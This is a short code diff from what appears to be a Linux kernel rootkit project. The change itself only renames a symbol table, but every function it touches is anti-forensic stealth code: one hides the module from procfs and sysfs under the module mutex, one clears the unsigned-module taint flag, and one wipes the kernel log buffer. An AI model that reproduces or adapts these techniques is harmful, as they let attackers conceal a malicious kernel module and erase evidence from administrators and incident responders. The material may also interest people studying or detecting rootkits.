@@ -18,20 +18,20 @@ static inline void rooti_hideme_from_sysfs(void)
 
 static inline void rooti_remove_taint(void)
 {
-    clear_bit(TAINT_UNSIGNED_MODULE, rooti_sym_repo.tainted_mask);
+    clear_bit(TAINT_UNSIGNED_MODULE, rooti_syms.tainted_mask);
 }
 
 static inline void rooti_clear_syslog(void)
 {
-    rooti_sym_repo.do_syslog(SYSLOG_ACTION_CLEAR, NULL, 0, SYSLOG_FROM_PROC);
+    rooti_syms.do_syslog(SYSLOG_ACTION_CLEAR, NULL, 0, SYSLOG_FROM_PROC);
 }
 
 void rooti_hideme(void)
 {
-    mutex_lock(rooti_sym_repo.module_mutex);
+    mutex_lock(rooti_syms.module_mutex);
     rooti_hideme_from_procfs();
     rooti_hideme_from_sysfs();
-    mutex_unlock(rooti_sym_repo.module_mutex);
+    mutex_unlock(rooti_syms.module_mutex);
 
     rooti_remove_taint();
     rooti_clear_syslog();
